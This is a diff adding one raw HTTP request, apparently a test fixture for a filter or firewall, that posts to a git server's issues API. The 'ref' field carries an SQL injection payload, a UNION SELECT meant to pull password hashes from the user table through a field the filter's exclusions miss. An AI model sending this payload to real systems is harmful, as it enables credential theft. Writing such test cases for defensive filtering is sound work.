@@ -1,0 +1,8 @@
+# SQL injection in an API field the exclusions don't cover.
+POST /api/v1/repos/alice/demo/issues HTTP/1.1
+Host: git.example.com
+User-Agent: curl/8.11.0
+Accept: application/json
+Content-Type: application/json
+
+{"title":"x","body":"y","ref":"main' UNION SELECT passwd FROM \"user\"--"}
